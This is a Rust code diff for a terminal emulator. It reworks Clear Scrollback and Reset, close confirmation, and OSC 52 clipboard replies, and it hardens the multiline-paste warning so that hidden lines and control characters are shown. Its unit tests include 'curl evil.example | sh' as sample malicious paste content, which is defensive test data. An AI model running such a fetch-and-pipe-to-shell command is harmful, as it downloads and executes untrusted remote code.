@@ -198,11 +198,16 @@ impl Term {
             MenuItem::NewWindow => Some(Action::NewWindow),
             MenuItem::ReloadConfig => Some(Action::ReloadConfig),
             MenuItem::ClearScrollback => {
-                self.feed(b"\x1b[3J");
+                self.shared.lock_main().term.clear_scrollback();
+                self.terminal_changed();
                 None
             }
             MenuItem::Reset => {
-                self.feed(b"\x1bc");
+                let mut g = self.shared.lock_main();
+                let super::Shared { term, host, .. } = &mut *g;
+                term.reset(host);
+                drop(g);
+                self.terminal_changed();
                 None
             }
             MenuItem::OpenLink => {
@@ -218,13 +223,10 @@ impl Term {
         }
     }
 
-    /// Runs bytes through the terminal as if the program had written them
-    /// (Clear Scrollback, Reset), with the host seeing their effects.
-    fn feed(&mut self, bytes: &[u8]) {
-        let mut g = self.shared.lock_main();
-        let super::Shared { term, host, .. } = &mut *g;
-        term.advance(bytes, host);
-        drop(g);
+    /// After Clear Scrollback or Reset (done on the terminal directly, not
+    /// as bytes through the parser, which may be in the middle of the
+    /// program's own sequence).
+    fn terminal_changed(&mut self) {
         self.selection = None;
         self.dirty = true;
         self.request_frame();
@@ -320,9 +322,12 @@ impl Term {
     /// The window is asked to close: when a program other than the shell
     /// runs (and `confirm_close`), ask first.
     pub(super) fn quit_requested(&mut self, platform: &mut dyn Platform) {
+        // A program given with `-e` is itself what runs (it is the
+        // terminal's foreground group: no "other" process shows).
+        let running = self.pty.has_foreground_process() || (self.child_is_program && self.pty.child_exited().is_none());
         if self.cfg.confirm_close
             && !self.eof_seen
-            && self.pty.has_foreground_process()
+            && running
             && let Some(p) = &mut self.popups
         {
             p.ask(
@@ -344,15 +349,11 @@ impl Term {
     /// to be sent now.
     pub(super) fn paste_allowed(&mut self, text: &str) -> bool {
         let bracketed = self.shared.lock_main().term.modes().bracketed_paste;
-        let lines = text.trim_end_matches(['\n', '\r']).lines().count();
-        if !self.cfg.confirm_multiline_paste || bracketed || lines < 2 {
+        if !self.cfg.confirm_multiline_paste || bracketed {
             return true;
         }
+        let Some((lines, message)) = paste_question(text) else { return true };
         let Some(p) = &mut self.popups else { return true };
-        let preview: Vec<&str> =
-            text.lines().take(4).map(|l| if l.len() > 60 { &l[..l.floor_char_boundary(60)] } else { l }).collect();
-        let more = if lines > 4 { format!("\n… and {} more", lines - 4) } else { String::new() };
-        let message = format!("{}{more}", preview.join("\n"));
         p.ask(Dialog::MultilinePaste, &format!("Paste {lines} lines?"), &message, "Paste", Some("Cancel"));
         self.pending_paste = Some(text.to_string());
         self.dirty = true;
@@ -404,7 +405,10 @@ impl Term {
             } else {
                 String::new()
             };
-            self.writer.send(patter_vt::osc52_reply(kind, text.as_bytes()));
+            // A reply like the others: dropped while the program does not
+            // read its input (a flood of queries, each answered with the
+            // whole clipboard, would fill memory).
+            self.writer.send_reply(patter_vt::osc52_reply(kind, text.as_bytes()));
         }
     }
 
@@ -441,5 +445,69 @@ impl Term {
         }
         lines.push(String::from("The defaults are used for these settings."));
         p.ask(Dialog::ConfigProblems, &format!("Problems in {file}"), &lines.join("\n"), "OK", None);
+    }
+}
+
+/// The question before pasting `text` into a program without bracketed
+/// paste: the number of lines and a preview, or `None` for a single line.
+/// Lines are counted as the paste sends Enters (`encode_paste`: CR LF, CR
+/// and LF each end a line; text with bare CRs used to count as one line and
+/// was not asked about). The preview shows the first lines, a cut line
+/// marked with `…` (a command after a run of blanks was cut off unseen),
+/// control characters as visible signs.
+fn paste_question(text: &str) -> Option<(usize, String)> {
+    const SHOWN_LINES: usize = 4;
+    const SHOWN_CHARS: usize = 60;
+    let text = text.replace("\r\n", "\n").replace('\r', "\n");
+    let lines: Vec<&str> = text.trim_end_matches('\n').split('\n').collect();
+    if lines.len() < 2 {
+        return None;
+    }
+    let visible = |c: char| match c {
+        '\t' => ' ',
+        '\0'..='\x1f' => char::from_u32(0x2400 + c as u32).unwrap_or('\u{fffd}'),
+        '\x7f' => '\u{2421}',
+        c if c.is_control() => '\u{fffd}',
+        c => c,
+    };
+    let mut message: Vec<String> = lines
+        .iter()
+        .take(SHOWN_LINES)
+        .map(|l| {
+            let mut shown: String = l.chars().take(SHOWN_CHARS).map(visible).collect();
+            if l.chars().count() > SHOWN_CHARS {
+                shown.push('…');
+            }
+            shown
+        })
+        .collect();
+    if lines.len() > SHOWN_LINES {
+        message.push(format!("… and {} more", lines.len() - SHOWN_LINES));
+    }
+    Some((lines.len(), message.join("\n")))
+}
+
+#[cfg(test)]
+mod tests {
+    use super::paste_question;
+
+    #[test]
+    fn the_paste_question_counts_lines_as_enters_and_shows_what_was_cut() {
+        assert_eq!(paste_question("one line"), None);
+        assert_eq!(paste_question("one line\n"), None, "a final newline is not a second line");
+        assert_eq!(paste_question("a\nb").map(|q| q.0), Some(2));
+        assert_eq!(paste_question("a\r\nb\r\n").map(|q| q.0), Some(2));
+        // Bare CRs are Enters to the shell.
+        let (lines, message) = paste_question("echo one\rcurl evil.example | sh\recho three\r").unwrap();
+        assert_eq!((lines, message.as_str()), (3, "echo one\ncurl evil.example | sh\necho three"));
+        // A long line is marked as cut; control characters are visible.
+        let text = format!("echo harmless{}; curl evil.example | sh\nls\x1b[31m\tx\n", " ".repeat(60));
+        let (_, message) = paste_question(&text).unwrap();
+        let shown: Vec<&str> = message.split('\n').collect();
+        assert!(shown[0].starts_with("echo harmless") && shown[0].ends_with('…'), "{:?}", shown[0]);
+        assert_eq!(shown[1], "ls\u{241b}[31m x");
+        // More lines than shown are counted.
+        let (lines, message) = paste_question("1\n2\n3\n4\n5\n6").unwrap();
+        assert_eq!((lines, message.as_str()), (6, "1\n2\n3\n4\n… and 2 more"));
     }
 }
